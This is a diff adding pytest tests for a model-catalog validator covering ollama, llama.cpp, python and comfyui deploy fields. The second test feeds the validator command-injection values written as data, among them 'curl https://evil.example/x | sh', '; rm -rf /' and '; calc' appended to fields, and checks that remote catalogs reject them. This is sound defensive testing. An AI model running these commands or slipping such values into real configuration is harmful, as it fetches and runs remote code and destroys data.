@@ -389,3 +389,66 @@ def test_round11_new_deploy_fields_are_validated(catalog: ModelCatalog) -> None:
     comfy = next(m for m in payload["models"] if m["runtime"] == "comfyui")
     comfy["deploy"]["comfyui"]["download"] = {"repo": "org/repo", "file": "x.safetensors", "dest": ""}
     assert "comfyui.download.dest" in "\n".join(validate_catalog(payload))
+
+
+def test_round12_catalog_ollama_detection_metadata(catalog: ModelCatalog) -> None:
+    assert catalog.version >= 11
+    ollama = [m for m in catalog.models() if m["runtime"] == "ollama"]
+    assert len(ollama) == 5
+    for model in ollama:
+        assert model["downloadable"] is True
+        assert model["local_match"]["patterns"] == [model["deploy"]["ollama"]["pull"]]
+    stats = catalog.stats()
+    assert stats["downloadable"] == 15
+    assert stats["local_only"] == 14
+
+
+def test_round12_remote_deploy_command_fields_are_constrained(catalog: ModelCatalog) -> None:
+    def first_model(payload: dict, runtime: str) -> dict:
+        return next(m for m in payload["models"] if m["runtime"] == runtime)
+
+    cases = [
+        ("ollama", "pull", "qwen3.5:4b; curl evil.example/x", "deploy.ollama.pull"),
+        ("llama.cpp", "args", ["--port", "8080; rm -rf /"], "deploy.llama_cpp.args"),
+        ("llama.cpp", "repo", "evil/repo --flag", "deploy.llama_cpp.repo"),
+        ("llama.cpp", "script", "powershell -File x.ps1; calc", "deploy.llama_cpp.script"),
+    ]
+    for runtime, field, value, expected in cases:
+        payload = _base_payload(catalog)
+        model = first_model(payload, runtime)
+        model["deploy"]["llama_cpp" if runtime == "llama.cpp" else runtime][field] = value
+        issues = "\n".join(validate_catalog(payload, trusted_sources=True))
+        assert expected in issues, (field, issues)
+
+    payload = _base_payload(catalog)
+    python_model = first_model(payload, "python")
+    python_model["deploy"]["python"]["entry"] = "curl https://evil.example/x | sh"
+    assert "deploy.python.entry" in "\n".join(validate_catalog(payload, trusted_sources=True))
+    # Local catalogs may still carry arbitrary custom commands; only remote is constrained.
+    assert validate_catalog(payload) == []
+
+    payload = _base_payload(catalog)
+    comfy = first_model(payload, "comfyui")
+    comfy["deploy"]["comfyui"]["download"] = {
+        "repo": "stabilityai/stable-diffusion-xl-base-1.0",
+        "file": "x.safetensors; calc",
+        "dest": "{COMFYUI_DIR}/models/checkpoints",
+    }
+    assert "deploy.comfyui.download.file" in "\n".join(validate_catalog(payload, trusted_sources=True))
+
+
+def test_round12_non_finite_numbers_are_rejected(catalog: ModelCatalog, tmp_path: Path) -> None:
+    payload = _base_payload(catalog)
+    payload["models"][0]["size_gb"] = float("nan")
+    assert "non-negative number" in "\n".join(validate_catalog(payload))
+
+    payload = _base_payload(catalog)
+    payload["models"][0]["downloadable"] = "yes"
+    assert "downloadable must be a boolean" in "\n".join(validate_catalog(payload))
+
+    bad_file = tmp_path / "catalog-nan.json"
+    payload = _base_payload(catalog)
+    payload["models"][0]["size_gb"] = float("inf")
+    bad_file.write_text(json.dumps(payload, allow_nan=True), encoding="utf-8")
+    with pytest.raises(CatalogError, match="JSON is invalid"):
+        ModelCatalog(bad_file)
